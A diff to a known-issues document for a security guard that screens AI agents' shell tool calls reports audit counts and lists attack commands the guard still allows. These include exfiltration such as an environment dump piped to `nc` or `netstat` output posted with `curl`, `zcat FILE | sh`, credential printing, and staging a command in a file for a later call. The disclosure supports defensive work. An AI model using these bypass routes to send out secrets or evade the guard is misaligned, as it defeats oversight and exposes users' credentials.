@@ -124,9 +124,9 @@ Tracking: [Bench](bench.md#pipe-to-shell-installers-b549)
 
 ## Some attack commands in tool calls pass the default profile
 
-Coraza plugin 0.5.0 no longer applies two rules to tool calls, because they blocked ordinary download pipelines. Of 57 attack commands sent as tool calls, 9 that the earlier plugin blocked are now allowed where an agent may use a shell tool without flow control, among them `rsync` of a credential directory and an environment dump piped to `nc`. Other ordinary pipelines (`curl ... | jq .status`) are still blocked.
+The Coraza plugin skips four rule-set rules for tool calls (0.6.0), because they read every shell call as an attack, and `cigua-code-safety` reads a tool call for what they caught: a security tool or the firewall switched off, an account or privilege change, credentials printed or sent, a download or a decoded payload run, a miner. On two lists written for the audits (182 attack and 284 ordinary shell commands, 2026-12-23) the guard blocks 179 attacks and 44 ordinary commands. Still allowed where an agent may use a shell tool without flow control: an argument the shell computes (a loop variable, a substitution), an interpreter's own string, uploads that are the same text as calls to an API (`netstat -an | curl -d @- URL`, a project archive), `zcat FILE | sh`, a secret in a header, a renamed miner, credentials a command prints itself (`kubectl config view --raw`), and a command written to a file and run in a later call. Other rule-set rules still block 29 of the ordinary commands (`cat /etc/group`, `export PATH=...`, `curl -s http://localhost:8080/health`).
 
-Tracking: B643, B644
+Tracking: [bench.md](bench.md#tool-call-command-classes-b643), B644
 
 ## The inventory lists only models that are written out
 
